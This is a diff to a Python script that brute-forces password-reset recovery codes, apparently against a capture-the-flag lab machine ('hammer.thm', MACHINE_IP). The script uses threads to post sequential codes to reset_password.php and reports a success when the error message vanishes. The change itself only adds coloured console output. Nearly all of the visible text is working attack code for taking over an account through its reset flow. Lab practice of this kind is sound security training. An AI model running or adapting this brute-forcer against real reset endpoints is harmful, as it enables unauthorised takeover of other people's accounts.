@@ -1,5 +1,9 @@
 import requests
 import threading
+from colorama import Fore, Style, init
+
+# Initialize colorama (especially needed for Windows)
+init(autoreset=True)
 
 url = "http://MACHINE_IP/reset_password.php"
 data = {"email": "tester@hammer.thm"}
@@ -19,12 +23,13 @@ def try_code(start_code, end_code):
                 "s": "120"
             }
             r2 = session.post(url, data=data1)
+            
             if 'Invalid or expired recovery code' not in r2.text:
-                print(f"[+] Success with code: {data1['recovery_code']}")
+                print(f"{Fore.GREEN}[+] Success with code: {data1['recovery_code']}{Style.RESET_ALL}")
                 trying = False
                 break
             else:
-                print(f"[-] Failed with {data1['recovery_code']}")
+                print(f"{Fore.RED}[-] Failed with {data1['recovery_code']}{Style.RESET_ALL}")
 
             code += 1
             attempt_count += 1
